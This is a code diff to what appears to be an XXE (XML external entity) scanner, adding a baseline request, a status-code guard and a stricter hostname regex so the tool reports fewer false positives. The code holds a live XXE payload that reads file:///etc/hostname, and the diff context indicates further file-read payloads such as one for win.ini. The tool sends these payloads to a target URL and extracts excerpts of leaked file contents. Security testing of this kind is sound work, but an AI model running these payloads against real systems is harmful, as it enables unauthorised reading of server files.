@@ -83,7 +83,7 @@ _PAYLOADS: tuple[tuple[str, str, str, str], ...] = (
         '<?xml version="1.0"?>\n'
         '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>\n'
         '<foo>&xxe;</foo>',
-        r"[a-z0-9][a-z0-9\-.]{2,62}",   # a hostname
+        r"(?<![<>/\"\w])[a-z0-9](?:[a-z0-9\-]{0,61}[a-z0-9])?(?:\.[a-z0-9](?:[a-z0-9\-]{0,61}[a-z0-9])?)*(?![<>/\"\w])",
     ),
     (
         "windows_win_ini",
@@ -257,6 +257,16 @@ def main() -> int:
     findings: list[dict] = []
     t_start = time.time()
 
+    # Baseline: send benign XML without any entity to capture the "normal"
+    # response. If a payload's response is identical to this baseline the
+    # entity was not expanded — matching against error-page text is the #1
+    # source of XXE false positives.
+    _baseline_body = '<?xml version="1.0"?>\n<foo>test</foo>'
+    baseline = _try_payload(url, method, _baseline_body, "application/xml",
+                            args.param, extras, cookie, _REQ_TIMEOUT)
+    baseline_text = (baseline.get("body") or "").strip()
+    baseline_status = baseline.get("status", 0)
+
     for (shape, ctype, body, marker) in _PAYLOADS:
         if time.time() - t_start >= _TOTAL_BUDGET_S:
             break
@@ -264,18 +274,27 @@ def main() -> int:
                            args.param, extras, cookie, _REQ_TIMEOUT)
         matched = False
         excerpt = ""
-        if res.get("body"):
-            m = re.search(marker, res["body"], re.IGNORECASE)
+        status = res.get("status", 0)
+        res_body = (res.get("body") or "").strip()
+
+        # Guard 1: skip matching on 4xx/5xx — the server rejected the
+        # request entirely so no entity expansion happened.
+        # Guard 2: skip when the response body is identical to the
+        # baseline (or when both are error pages with the same body) —
+        # the entity text did not appear in the output.
+        body_differs = res_body != baseline_text
+        status_ok = 100 <= status < 400
+
+        if res_body and status_ok and body_differs:
+            m = re.search(marker, res_body, re.IGNORECASE)
             if m:
                 matched = True
-                # Take a short excerpt around the marker so operators can
-                # see the leaked file content without the full dump.
                 _s = max(0, m.start() - 40)
-                _e = min(len(res["body"]), m.end() + 120)
-                excerpt = res["body"][_s:_e]
+                _e = min(len(res_body), m.end() + 120)
+                excerpt = res_body[_s:_e]
         trace.append({
             "shape": shape,
-            "status": res.get("status"),
+            "status": status,
             "elapsed_ms": res.get("elapsed_ms"),
             "len": res.get("len"),
             "note": res.get("note", ""),
